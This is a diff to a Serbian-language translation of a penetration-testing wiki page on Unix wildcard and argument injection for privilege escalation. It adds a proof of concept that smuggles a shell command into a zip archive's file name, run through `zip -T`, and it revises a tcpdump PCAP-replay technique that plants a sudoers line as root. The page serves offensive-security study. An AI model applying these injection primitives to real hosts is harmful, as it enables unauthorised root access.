@@ -2,9 +2,11 @@
 
 {{#include ../../banners/hacktricks-training.md}}
 
-> Do **ubrizgavanja argumenata** pomoću džoker znaka (poznatog i kao *glob*) dolazi kada privilegovana skripta pokrene Unix binarnu datoteku kao što su `tar`, `chown`, `rsync`, `zip`, `7z`, … sa nenavedenim džoker znakom kao što je `*`.  
-> Pošto ljuska proširi džoker znak **pre** pokretanja binarne datoteke, napadač koji može da kreira datoteke u radnom direktorijumu može da napravi nazive datoteka koji počinju znakom `-`, pa će biti protumačeni kao **opcije umesto podataka**, čime se efektivno ubacuju proizvoljne zastavice, pa čak i komande.<sup>[[6]](#references)</sup>
-> Ova stranica prikuplja najkorisnije primitive, novija istraživanja i savremene načine otkrivanja za period 2023–2025.
+> Убацивање аргумената преко џокера (познатог и као *glob*) **настаје када** привилегована скрипта покрене Unix бинарни програм као што су `tar`, `chown`, `rsync`, `zip`, `7z`, … са нецитираним џокером као што је `*`.  
+> Пошто љуска проширује џокер **пре** него што покрене бинарни програм, нападач који може да креира датотеке у радном директоријуму може да направи називе датотека који почињу са `-`, тако да се тумаче као **опције уместо података**, чиме се ефективно подмећу произвољне заставице или чак команде.<sup>[[6]](#references)</sup>
+> Ова страница прикупља корисне технике и најновија истраживања до 2026. године.
+
+За откривање привилегованих послова погледајте [cron и systemd тајмере](../processes-crontab-systemd-dbus/cron-and-systemd-timers.md). За изложеност rsync-а специфичну за демоне погледајте [тестирање rsync-а на продор](../../network-services-pentesting/873-pentesting-rsync.md).
 
 ## chown / chmod
 
@@ -107,7 +109,24 @@ touch @root.txt                  # tells 7z to use root.txt as file list
 
 ## zip
 
-Постоје два веома практична начина напада када апликација прослеђује кориснички контролисана имена датотека програму `zip` (било преко џокер-знака, било набрајањем имена без `--`).<sup>[[2]](#references)[[3]](#references)</sup>
+### <span class="translation-source-anchor" id="archive-name-injection-in-info-zip-zip--t"></span>Ubacivanje naredbi preko naziva arhive u Info-ZIP-u `zip -T`
+
+Postoji zasebno mesto za izvršavanje koda kada privilegovani omotač **proverava arhivu čiji naziv je odabrao napadač** pomoću `zip -T`, čak i ako omotač prosleđuje taj naziv kao jedan argument pod navodnicima i nikada ne proširuje `*`. Pogođene Unix verzije Info-ZIP-a umeću putanju arhive u naredbu koja se koristi za pokretanje programa za proveru. Metaznakovi ljuske u **nazivu datoteke** arhive, a ne u unosu arhive niti u ubačenoj opciji `-TT`, mogu zatim da izvrše naredbe sa identitetom omotača.<sup>[[19]](#references)[[20]](#references)</sup>
+
+Proverite status zakrpa instaliranog paketa: Debian je ovo ispravio u verziji `zip` 3.0-16, a zakrpe koje su proizvođači naknadno preneli mogu koristiti drugu verziju. macOS verzija programa `zip` nije bila pogođena u prvobitnom izveštaju.<sup>[[19]](#references)[[21]](#references)</sup>
+
+U privremenom testnom direktorijumu na pogođenoj verziji, ova bezopasna proba pravi arhivu čiji doslovni naziv datoteke sadrži sintaksu ljuske, a zatim traži od `zip -T` da je proveri. Datoteka sa oznakom pokazuje da je naredbu za proveru obradila ljuska; za to **nije** potrebna kontrola nad sadržajem arhive, osim pravljenja ispravne arhive.<sup>[[19]](#references)[[20]](#references)</sup>
+
+```bash
+printf 'test\n' > input.txt
+zip "';id >marker;'.zip" input.txt
+zip -T "';id >marker;'.zip"
+cat marker
+```
+
+### <span class="translation-source-anchor" id="option-looking-member-filenames"></span>Nazivi članova koji liče na opcije
+
+Postoje još dva praktična primitiva kada aplikacija prosleđuje nazive datoteka pod kontrolom korisnika programu `zip` (bilo preko džoker-znaka ili nabrajanjem naziva bez `--`). Za njih je potrebna kontrola nad argumentima koji se prosleđuju kao *članovi* , a ne nad putanjom arhive.<sup>[[2]](#references)[[3]](#references)</sup>
 
 - RCE преко пробне куке: `-T` омогућава „тестирање архиве“, а `-TT <cmd>` замењује програм за тестирање произвољним програмом (дуги облик: `--unzip-command <cmd>`). Ако можете да убаците имена датотека која почињу са `-`, раздвојте заставице у различита имена датотека да би обрада кратких опција функционисала.<sup>[[2]](#references)[[3]](#references)</sup>
 
@@ -260,10 +279,10 @@ sudo tcpdump -c10 -w/var/cache/captures/a/ -Z root \
   -F /var/cache/captures/filter.aaaaaaaa-aaaa-aaaa-aaaa-aaaaaaaaaaaa
 ```
 
-- Упис произвољног садржаја поновним пуштањем припремљеног PCAP-а преко `-r` (нпр. за додавање реда у sudoers).<sup>[[3]](#references)[[18]](#references)</sup>
+- PCAP-strukturisano upisivanje ponovnim reprodukovanjem posebno napravljenog zapisa preko `-r`. Izlaz `-w` sadrži binarna PCAP zaglavlja, pa to **nije** opšti zapis proizvoljnih bajtova uz potpuno očuvanje tačnosti. Tekstualni potrošač kao što je sudoers i dalje može prihvatiti kasniju liniju sadržaja uprkos tome što odbacuje zaglavlje kao neispravnu sintaksu; proverite ponašanje tog potrošača pre nego što se oslonite na upis.<sup>[[3]](#references)[[18]](#references)</sup>
 
 <details>
-<summary>Направите PCAP који садржи тачан ASCII садржај и упишите га као root</summary>
+<summary>Ponovo reprodukujte PCAP sa ugrađenom sudoers linijom</summary>
 
 ```bash
 # On attacker box: craft a UDP packet stream that carries the target line
@@ -275,6 +294,7 @@ cat sudoers | nc -u 127.0.0.1 9001; kill %1
 sudo tcpdump -c10 -w/var/cache/captures/a/ -Z root \
   -r sudoers.pcap -w /etc/sudoers.d/1111-aaaa \
   -F /var/cache/captures/filter.aaaaaaaa-aaaa-aaaa-aaaa-aaaaaaaaaaaa
+# The output begins with PCAP bytes; validate the target parser before using it.
 ```
 
 </details>
@@ -288,6 +308,8 @@ sudo tcpdump -c10 -w/var/cache/captures/a/ -V /root/root.txt \
 ```
 
 ---
+
+
 
 ## <span class="translation-source-anchor" id="references"></span>Literatura
 
@@ -309,5 +331,7 @@ sudo tcpdump -c10 -w/var/cache/captures/a/ -V /root/root.txt \
 - [16] [Git configuration documentation](https://git-scm.com/docs/git-config)
 - [17] [приручник за OpenBSD `scp`](https://man.openbsd.org/scp)
 - [18] [приручник за tcpdump(8)](https://man7.org/linux/man-pages/man8/tcpdump.8.html)
-
+- [19] [Harry Sintonen - ubrizgavanje komandi kroz opciju testiranja programa Info-ZIP](https://sintonen.fi/advisories/infozip-test-option-command-injection.txt)
+- [20] [oss-security - objava o ubrizgavanju komandi kroz opciju testiranja programa Info-ZIP](https://www.openwall.com/lists/oss-security/2026/08/14/1)
+- [21] [Debian – ispravka ubacivanja komandi u Info-ZIP](https://sources.debian.org/data/main/z/zip/3.0-16/debian/patches/fix-command-injection.patch)
 {{#include ../../banners/hacktricks-training.md}}
